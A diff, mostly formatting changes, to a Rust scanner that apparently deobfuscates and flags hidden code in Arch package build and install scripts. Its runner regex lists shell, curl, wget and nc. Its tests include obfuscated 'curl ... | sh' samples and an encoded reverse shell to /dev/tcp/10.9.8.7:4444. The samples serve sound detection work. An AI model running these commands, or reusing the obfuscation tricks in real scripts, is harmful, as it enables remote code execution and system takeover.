@@ -23,7 +23,9 @@ fn assign_re() -> &'static Regex {
 
 fn ref_re() -> &'static Regex {
     static R: OnceLock<Regex> = OnceLock::new();
-    R.get_or_init(|| Regex::new(r"\$\{([A-Za-z_][A-Za-z0-9_]*)\}|\$([A-Za-z_][A-Za-z0-9_]*)").expect("ref regex"))
+    R.get_or_init(|| {
+        Regex::new(r"\$\{([A-Za-z_][A-Za-z0-9_]*)\}|\$([A-Za-z_][A-Za-z0-9_]*)").expect("ref regex")
+    })
 }
 
 const KEEP: &[&str] = &[
@@ -68,7 +70,10 @@ pub fn literal_vars(text: &str) -> HashMap<String, String> {
         }
     }
     seen.into_iter()
-        .filter_map(|(k, v)| v.filter(|v| !v.is_empty() && v.len() <= 512).map(|v| (k, v)))
+        .filter_map(|(k, v)| {
+            v.filter(|v| !v.is_empty() && v.len() <= 512)
+                .map(|v| (k, v))
+        })
         .collect()
 }
 
@@ -105,7 +110,11 @@ fn unescape(body: &str) -> Option<String> {
         let c = b[i + 1];
         match c {
             b'x' => {
-                let h: String = body[i + 2..].chars().take(2).take_while(|c| c.is_ascii_hexdigit()).collect();
+                let h: String = body[i + 2..]
+                    .chars()
+                    .take(2)
+                    .take_while(|c| c.is_ascii_hexdigit())
+                    .collect();
                 if h.is_empty() {
                     out.push(c);
                     i += 2;
@@ -116,15 +125,27 @@ fn unescape(body: &str) -> Option<String> {
             }
             b'u' | b'U' => {
                 let max = if c == b'u' { 4 } else { 8 };
-                let h: String = body[i + 2..].chars().take(max).take_while(|c| c.is_ascii_hexdigit()).collect();
+                let h: String = body[i + 2..]
+                    .chars()
+                    .take(max)
+                    .take_while(|c| c.is_ascii_hexdigit())
+                    .collect();
                 let ch = u32::from_str_radix(&h, 16).ok().and_then(char::from_u32)?;
                 let mut buf = [0u8; 4];
                 out.extend_from_slice(ch.encode_utf8(&mut buf).as_bytes());
                 i += 2 + h.len();
             }
             b'0'..=b'7' => {
-                let o: String = body[i + 1..].chars().take(4).take_while(|c| ('0'..='7').contains(c)).collect();
-                let o = if o.len() == 4 && o.starts_with('0') { o } else { o.chars().take(3).collect() };
+                let o: String = body[i + 1..]
+                    .chars()
+                    .take(4)
+                    .take_while(|c| ('0'..='7').contains(c))
+                    .collect();
+                let o = if o.len() == 4 && o.starts_with('0') {
+                    o
+                } else {
+                    o.chars().take(3).collect()
+                };
                 out.push(u8::try_from(u32::from_str_radix(&o, 8).ok()? & 0xff).ok()?);
                 i += 1 + o.len();
             }
@@ -162,14 +183,20 @@ fn printf_re() -> &'static Regex {
 }
 
 fn has_escapes(s: &str) -> bool {
-    s.contains("\\x") || s.as_bytes().windows(2).any(|w| w[0] == b'\\' && (b'0'..=b'7').contains(&w[1]))
+    s.contains("\\x")
+        || s.as_bytes()
+            .windows(2)
+            .any(|w| w[0] == b'\\' && (b'0'..=b'7').contains(&w[1]))
 }
 
 pub fn untrick(line: &str) -> String {
     let mut s = ansi_re()
         .replace_all(line, |c: &regex::Captures| {
             unescape(&c[1])
-                .filter(|u| u.chars().all(|ch| !ch.is_control() || ch == '\n' || ch == '\t'))
+                .filter(|u| {
+                    u.chars()
+                        .all(|ch| !ch.is_control() || ch == '\n' || ch == '\t')
+                })
                 .map(|u| u.replace('\n', " "))
                 .unwrap_or_else(|| c[0].to_string())
         })
@@ -180,7 +207,10 @@ pub fn untrick(line: &str) -> String {
             if !has_escapes(body) {
                 return c[0].to_string();
             }
-            match unescape(body).filter(|u| u.chars().all(|ch| !ch.is_control() || ch == '\n' || ch == '\t')) {
+            match unescape(body).filter(|u| {
+                u.chars()
+                    .all(|ch| !ch.is_control() || ch == '\n' || ch == '\t')
+            }) {
                 Some(u) => format!("printf '{}'", u.replace('\n', " ")),
                 None => c[0].to_string(),
             }
@@ -200,11 +230,21 @@ pub fn untrick(line: &str) -> String {
                 continue;
             }
         }
-        if (c == '\'' || c == '"') && prev.is_some_and(|p| p.is_ascii_alphanumeric()) && next.is_some_and(|n| n.is_ascii_alphanumeric()) {
+        if (c == '\'' || c == '"')
+            && prev.is_some_and(|p| p.is_ascii_alphanumeric())
+            && next.is_some_and(|n| n.is_ascii_alphanumeric())
+        {
             i += 1;
             continue;
         }
-        if c == '\\' && next.is_some_and(|n| n.is_ascii_alphabetic()) && prev.is_none_or(|p| p.is_ascii_alphanumeric() || p.is_whitespace() || matches!(p, '|' | ';' | '&' | '(' | '`')) {
+        if c == '\\'
+            && next.is_some_and(|n| n.is_ascii_alphabetic())
+            && prev.is_none_or(|p| {
+                p.is_ascii_alphanumeric()
+                    || p.is_whitespace()
+                    || matches!(p, '|' | ';' | '&' | '(' | '`')
+            })
+        {
             i += 1;
             continue;
         }
@@ -238,7 +278,11 @@ fn printable(b: &[u8]) -> bool {
         .count();
     let letters = s.chars().filter(|c| c.is_alphabetic()).count();
     let n = s.chars().count();
-    good * 100 >= n * 97 && letters * 4 >= n && s.contains(|c: char| c == ' ' || c == '/' || c == '.' || c == '=' || c == '(' || c == ':')
+    good * 100 >= n * 97
+        && letters * 4 >= n
+        && s.contains(|c: char| {
+            c == ' ' || c == '/' || c == '.' || c == '=' || c == '(' || c == ':'
+        })
 }
 
 fn b64_val(c: u8) -> Option<u32> {
@@ -253,7 +297,10 @@ fn b64_val(c: u8) -> Option<u32> {
 }
 
 pub fn b64(s: &str) -> Option<Vec<u8>> {
-    let t: Vec<u8> = s.bytes().filter(|b| !b.is_ascii_whitespace() && *b != b'=').collect();
+    let t: Vec<u8> = s
+        .bytes()
+        .filter(|b| !b.is_ascii_whitespace() && *b != b'=')
+        .collect();
     if t.len() % 4 == 1 {
         return None;
     }
@@ -273,7 +320,7 @@ pub fn b64(s: &str) -> Option<Vec<u8>> {
 
 fn hex(s: &str) -> Option<Vec<u8>> {
     let t: Vec<u8> = s.bytes().filter(|b| b.is_ascii_hexdigit()).collect();
-    if t.len() % 2 != 0 {
+    if !t.len().is_multiple_of(2) {
         return None;
     }
     t.chunks(2)
@@ -326,13 +373,20 @@ fn num_re() -> &'static Regex {
 
 fn rev_re() -> &'static Regex {
     static R: OnceLock<Regex> = OnceLock::new();
-    R.get_or_init(|| Regex::new(r"\brev\b|\[::-1\]|\.reverse\(\)|split\(''\)\.reverse").expect("rev"))
+    R.get_or_init(|| {
+        Regex::new(r"\brev\b|\[::-1\]|\.reverse\(\)|split\(''\)\.reverse").expect("rev")
+    })
 }
 
 fn from_codes(s: &str) -> Option<Vec<u8>> {
     num_re()
         .find_iter(s)
-        .map(|m| m.as_str().parse::<u16>().ok().and_then(|v| u8::try_from(v).ok()))
+        .map(|m| {
+            m.as_str()
+                .parse::<u16>()
+                .ok()
+                .and_then(|v| u8::try_from(v).ok())
+        })
         .collect()
 }
 
@@ -357,7 +411,8 @@ fn candidates(text: &str) -> Vec<Vec<u8>> {
     let mut out: Vec<Vec<u8>> = Vec::new();
     for m in b64r.find_iter(text) {
         let s = m.as_str();
-        let mixed = s.bytes().any(|b| b.is_ascii_uppercase()) && s.bytes().any(|b| b.is_ascii_lowercase());
+        let mixed =
+            s.bytes().any(|b| b.is_ascii_uppercase()) && s.bytes().any(|b| b.is_ascii_lowercase());
         if !mixed && !s.bytes().all(|b| b.is_ascii_hexdigit()) {
             continue;
         }
@@ -376,7 +431,11 @@ fn candidates(text: &str) -> Vec<Vec<u8>> {
     }
     for m in escr.find_iter(text) {
         let s = m.as_str();
-        let d = if s.starts_with('%') { pct(s) } else { unescape(s).map(String::into_bytes) };
+        let d = if s.starts_with('%') {
+            pct(s)
+        } else {
+            unescape(s).map(String::into_bytes)
+        };
         if let Some(d) = d {
             out.push(d);
         }
@@ -424,8 +483,10 @@ fn dig(bytes: Vec<u8>, depth: usize, out: &mut Vec<String>) {
 
 fn b64_line(t: &str) -> bool {
     t.len() >= 40
-        && t.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'='))
-        && t.bytes().any(|b| b.is_ascii_digit() || b == b'+' || b == b'/')
+        && t.bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'='))
+        && t.bytes()
+            .any(|b| b.is_ascii_digit() || b == b'+' || b == b'/')
 }
 
 pub fn payloads(text: &str, skip: impl Fn(&str) -> bool) -> Vec<(usize, String)> {
@@ -437,7 +498,16 @@ pub fn payloads(text: &str, skip: impl Fn(&str) -> bool) -> Vec<(usize, String)>
         if b64_line(t) {
             let start = i;
             let mut joined = String::new();
-            while i < lines.len() && b64_line(lines[i].trim()) || (i < lines.len() && i > start && lines[i].trim().ends_with('=') && lines[i].trim().len() < 80 && lines[i].trim().bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'='))) {
+            while i < lines.len() && b64_line(lines[i].trim())
+                || (i < lines.len()
+                    && i > start
+                    && lines[i].trim().ends_with('=')
+                    && lines[i].trim().len() < 80
+                    && lines[i]
+                        .trim()
+                        .bytes()
+                        .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'=')))
+            {
                 joined.push_str(lines[i].trim());
                 i += 1;
             }
@@ -490,7 +560,14 @@ fn runner_re() -> &'static Regex {
     R.get_or_init(|| Regex::new(r"(?:^|[\s;|&(`])(?:sh|bash|zsh|eval|exec|python[0-9.]*|perl|curl|wget|nc|chmod|rm|source)\s").expect("runner"))
 }
 
-pub fn hidden(file: &str, kind: Kind, text: &str, pkgname: &str, known: &[Finding], iocs_out: &mut Vec<&'static str>) -> Vec<Finding> {
+pub fn hidden(
+    file: &str,
+    kind: Kind,
+    text: &str,
+    pkgname: &str,
+    known: &[Finding],
+    iocs_out: &mut Vec<&'static str>,
+) -> Vec<Finding> {
     if !matches!(kind, Kind::Pkgbuild | Kind::Install | Kind::Script) {
         return vec![];
     }
@@ -540,7 +617,8 @@ pub fn hidden(file: &str, kind: Kind, text: &str, pkgname: &str, known: &[Findin
             f.snippet = format!("decoded: {}", short(&p));
             out.push(f);
         }
-        if !hit && runner_re().is_match(&format!(" {p}")) && !have.contains(&("hidden-code", line)) {
+        if !hit && runner_re().is_match(&format!(" {p}")) && !have.contains(&("hidden-code", line))
+        {
             have.push(("hidden-code", line));
             out.push(Finding {
                 rule: "hidden-code",
@@ -564,15 +642,24 @@ mod tests {
         assert_eq!(untrick("c'u'rl -s x | b\"\"ash"), "curl -s x | bash");
         assert_eq!(untrick("\\c\\u\\r\\l x"), "curl x");
         assert_eq!(untrick("$'\\x63\\x75\\x72\\x6c' x"), "curl x");
-        assert_eq!(untrick("$(printf '\\143\\165\\162\\154') x"), "$(printf 'curl') x");
-        assert_eq!(untrick("install -Dm644 \"$srcdir/a\" \"$pkgdir/b\""), "install -Dm644 \"$srcdir/a\" \"$pkgdir/b\"");
+        assert_eq!(
+            untrick("$(printf '\\143\\165\\162\\154') x"),
+            "$(printf 'curl') x"
+        );
+        assert_eq!(
+            untrick("install -Dm644 \"$srcdir/a\" \"$pkgdir/b\""),
+            "install -Dm644 \"$srcdir/a\" \"$pkgdir/b\""
+        );
     }
 
     #[test]
     fn literal_vars_expand() {
         let t = "a=cu\nb='rl'\n_u=\"https://x.example/p\"\nbuild() {\n  $a$b ${_u} | sh\n}\n";
         let v = literal_vars(t);
-        assert_eq!(expand_vars("  $a$b ${_u} | sh", &v), "  curl https://x.example/p | sh");
+        assert_eq!(
+            expand_vars("  $a$b ${_u} | sh", &v),
+            "  curl https://x.example/p | sh"
+        );
         let v = literal_vars("x=1\nx=2\n");
         assert!(v.is_empty());
     }
@@ -585,15 +672,29 @@ mod tests {
             .arg(format!("printf '%s' '{inner}' | base64 -w0 | base64 -w0"))
             .output()
             .unwrap();
-        let line = format!("echo {} | base64 -d | base64 -d | sh", String::from_utf8(enc.stdout).unwrap());
+        let line = format!(
+            "echo {} | base64 -d | base64 -d | sh",
+            String::from_utf8(enc.stdout).unwrap()
+        );
         let p = payloads(&line, |_| false);
         assert!(p.iter().any(|(_, s)| s == inner), "{p:?}");
         let h: String = inner.bytes().map(|b| format!("\\x{b:02x}")).collect();
-        assert!(payloads(&format!("eval \"$(printf '{h}')\""), |_| false).iter().any(|(_, s)| s == inner));
+        assert!(payloads(&format!("eval \"$(printf '{h}')\""), |_| false)
+            .iter()
+            .any(|(_, s)| s == inner));
         let r: String = inner.chars().rev().collect();
-        assert!(payloads(&format!("eval \"$(echo '{r}' | rev)\""), |_| false).iter().any(|(_, s)| s == inner));
+        assert!(
+            payloads(&format!("eval \"$(echo '{r}' | rev)\""), |_| false)
+                .iter()
+                .any(|(_, s)| s == inner)
+        );
         let codes: Vec<String> = inner.bytes().map(|b| b.to_string()).collect();
-        assert!(payloads(&format!("eval(String.fromCharCode({}))", codes.join(",")), |_| false).iter().any(|(_, s)| s == inner));
+        assert!(payloads(
+            &format!("eval(String.fromCharCode({}))", codes.join(",")),
+            |_| false
+        )
+        .iter()
+        .any(|(_, s)| s == inner));
     }
 
     #[test]
@@ -603,13 +704,22 @@ mod tests {
             .arg("printf 'bash -i >& /dev/tcp/10.9.8.7/4444 0>&1' | gzip | base64 -w0")
             .output()
             .unwrap();
-        let line = format!("echo {} | base64 -d | gunzip | sh", String::from_utf8(out.stdout).unwrap());
-        assert!(payloads(&line, |_| false).iter().any(|(_, s)| s.contains("/dev/tcp/")));
+        let line = format!(
+            "echo {} | base64 -d | gunzip | sh",
+            String::from_utf8(out.stdout).unwrap()
+        );
+        assert!(payloads(&line, |_| false)
+            .iter()
+            .any(|(_, s)| s.contains("/dev/tcp/")));
     }
 
     #[test]
     fn hashes_and_ids_are_not_payloads() {
         let t = "_commit=4f1c2a9e8b7d6c5f4e3d2c1b0a9f8e7d6c5b4a39\nsha256sums=('aa')\nurl=https://github.com/SomeOwner/SomeProject\n_appid=AbCdEfGhIjKlMnOpQrSt\n";
-        assert!(payloads(t, |_| false).is_empty(), "{:?}", payloads(t, |_| false));
+        assert!(
+            payloads(t, |_| false).is_empty(),
+            "{:?}",
+            payloads(t, |_| false)
+        );
     }
 }
